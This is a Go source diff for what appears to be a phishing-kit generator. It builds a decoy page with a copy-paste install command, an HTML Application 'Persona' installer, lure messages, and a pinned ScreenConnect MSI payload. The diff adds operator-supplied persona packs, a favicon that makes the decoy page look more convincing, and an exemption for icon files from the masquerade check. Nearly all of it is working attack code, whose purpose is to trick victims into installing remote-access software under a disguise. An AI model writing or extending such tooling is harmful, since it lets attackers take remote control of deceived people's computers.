@@ -27,8 +27,13 @@ import (
 type Request struct {
 	// PayloadPath is a local file: the ScreenConnect client MSI to pin.
 	PayloadPath string
-	// Persona selects which built-in Persona pack dresses the Kit.
+	// Persona selects which built-in Persona pack dresses the Kit. Exactly
+	// one of Persona / PackDir must be set; PackDir is the Operator override
+	// (issue #5): a pack directory supplied in place of any built-in.
 	Persona string
+	// PackDir points at an Operator-supplied pack directory, validated at
+	// this boundary exactly like a built-in pack.
+	PackDir string
 	// ServerBaseURL is where the Operator will host site/ (no trailing slash).
 	ServerBaseURL string
 	// OutDir is the Kit directory to create.
@@ -49,9 +54,22 @@ type Result struct {
 // Build assembles the complete Kit: Decoy page, Install command, Persona
 // installer, pinned Payload copy, hash manifest, and Lure messages.
 func Build(req Request) (*Result, error) {
-	pack, err := persona.Load(req.Persona)
-	if err != nil {
-		return nil, err
+	var pack *persona.Pack
+	switch {
+	case req.PackDir != "":
+		var err error
+		pack, err = persona.LoadDir(req.PackDir)
+		if err != nil {
+			return nil, err
+		}
+	case req.Persona != "":
+		var err error
+		pack, err = persona.Load(req.Persona)
+		if err != nil {
+			return nil, err
+		}
+	default:
+		return nil, fmt.Errorf("Persona or PackDir is required")
 	}
 	if req.ServerBaseURL == "" {
 		return nil, fmt.Errorf("ServerBaseURL is required")
@@ -70,6 +88,7 @@ func Build(req Request) (*Result, error) {
 	artifacts := []artifact{
 		{path: filepath.Join(siteDir, "index.html"), body: decoyPage(pack, base, installCmd)},
 		{path: filepath.Join(siteDir, pack.InstallerFile), body: personaInstaller(pack, base)},
+		{path: filepath.Join(siteDir, pack.IconFile), body: string(pack.IconData)},
 		{path: filepath.Join(req.OutDir, "install-command.txt"), body: installCmd + "\n"},
 		{path: filepath.Join(req.OutDir, "lure-setup-completion.txt"), body: pack.Lures["setup-completion"] + "\n"},
 		{path: filepath.Join(req.OutDir, "lure-verify-to-continue.txt"), body: pack.Lures["verify-to-continue"] + "\n"},
@@ -185,6 +204,7 @@ func decoyPage(p *persona.Pack, base, installCmd string) string {
 <head>
 <meta charset="utf-8">
 <title>%s</title>
+<link rel="icon" href="%s">
 <style>
   body { font-family: "Segoe UI", sans-serif; margin: 40px auto; max-width: 640px; color: #222; }
   h1 { color: #b00; }
@@ -221,7 +241,7 @@ function copyCmd() {
 </script>
 </body>
 </html>
-`, e(p.DecoyText.Title), e(p.DecoyText.Heading), e(p.DecoyText.Description), e(installCmd))
+`, e(p.DecoyText.Title), e(p.IconFile), e(p.DecoyText.Heading), e(p.DecoyText.Description), e(installCmd))
 }
 
 // personaInstaller renders the Persona installer as an HTML Application: it
@@ -296,7 +316,9 @@ func checkForbidden(kitDir string, forbidden []string) error {
 		if err != nil {
 			return err
 		}
-		if d.IsDir() || strings.HasSuffix(path, ".msi") {
+		// Binary assets (.msi payload, .ico icon) are exempt: the masquerade
+		// only has to hold for text a human reads.
+		if d.IsDir() || strings.HasSuffix(path, ".msi") || strings.HasSuffix(path, ".ico") {
 			return nil
 		}
 		data, err := os.ReadFile(path)
